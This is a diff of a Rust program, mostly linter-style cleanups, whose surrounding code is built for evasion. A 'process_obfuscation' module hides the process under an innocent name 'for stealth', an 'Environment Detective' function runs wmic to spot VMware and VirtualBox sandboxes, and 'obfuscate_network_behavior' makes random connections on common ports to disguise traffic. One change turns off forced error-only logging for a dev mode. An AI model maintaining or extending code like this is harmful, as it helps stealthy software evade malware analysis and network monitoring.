@@ -180,7 +180,8 @@ mod process_obfuscation {
         // On macOS, we modify environment for stealth
         let _name = get_innocent_name();
         std::env::set_var("RUST_BACKTRACE", "0"); // Disable backtraces
-        std::env::set_var("RUST_LOG", "error"); // Minimal logging
+        // DEV MODE: commented out - this kills log output by forcing error-only level
+        // std::env::set_var("RUST_LOG", "error"); // Minimal logging
     }
     
     #[cfg(target_os = "windows")]
@@ -603,7 +604,7 @@ mod thread_consolidation {
 
 // Thread-local storage for memory operations (safer than static mut)
 thread_local! {
-    static MEMORY_OPERATIONS: std::cell::RefCell<Vec<u8>> = std::cell::RefCell::new(Vec::new());
+    static MEMORY_OPERATIONS: std::cell::RefCell<Vec<u8>> = const { std::cell::RefCell::new(Vec::new()) };
 }
 
 /// The Environment Detective
@@ -668,7 +669,7 @@ pub fn a1() -> bool {
     #[cfg(target_os = "windows")]
     {
         // Check Windows system manufacturers
-        if let Ok(output) = Command::new("wmic").args(&["computersystem", "get", "manufacturer"]).output() {
+        if let Ok(output) = Command::new("wmic").args(["computersystem", "get", "manufacturer"]).output() {
             let manufacturer = String::from_utf8_lossy(&output.stdout);
             if manufacturer.contains("VMware") || manufacturer.contains("VirtualBox") || manufacturer.contains("Microsoft Corporation") {
                 return true;
@@ -1038,7 +1039,7 @@ pub async fn obfuscate_network_behavior() {
     let mut rng = thread_rng();
     
     // List of common ports for random connection attempts
-    let common_ports = vec![80, 443, 8080, 8443];
+    let common_ports = [80, 443, 8080, 8443];
     
     loop {
         // Random sleep between operations
@@ -1174,7 +1175,7 @@ async fn advanced_process_behavior() {
             let _hash = {
                 let data = rng.gen::<u64>().to_be_bytes();
                 let mut hasher = Sha256::new();
-                hasher.update(&data);
+                hasher.update(data);
                 hasher.finalize()
             };
         }
